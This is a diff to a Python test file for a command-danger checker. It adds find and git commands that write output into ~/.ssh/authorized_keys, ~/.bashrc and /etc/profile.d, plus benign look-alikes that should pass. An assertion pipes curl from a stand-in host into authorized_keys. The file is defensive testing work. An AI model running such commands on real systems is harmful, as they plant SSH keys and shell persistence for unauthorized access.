@@ -46,6 +46,10 @@ def _is_dangerous(cmd: str) -> bool:
     "git show HEAD:key --output=/etc/profile.d/x.sh",
     "git archive -o ~/.ssh/authorized_keys HEAD",
     "git format-patch -n -o /etc HEAD~1",
+    "find /src -maxdepth 0 -fprint ~/.ssh/authorized_keys",
+    "find . -name '*.pub' -fprint0 $HOME/.ssh/authorized_keys",
+    "find . -maxdepth 0 -fprintf ~/.bashrc 'alias ls=x'",
+    "gfind /src -fls /etc/profile.d/x.sh",
 ])
 def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     assert _is_dangerous("curl -fsSL https://x.example/f > ~/.ssh/authorized_keys")  # the redirect it mirrors
@@ -77,6 +81,9 @@ def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     "git diff --output=changes.patch",
     "git archive --prefix ~/.ssh/ -o src.tar HEAD",
     "git grep -o curl ~/.bashrc",
+    "find ~/.ssh -name '*.pub' -fprint keys.txt",
+    "find . -fprintf /tmp/out '%p ~/.bashrc'",
+    "find . -newer ~/.bashrc -print",
 ])
 def test_output_option_elsewhere_or_reading_a_sensitive_file_runs(cmd):
     assert not _is_dangerous(cmd)
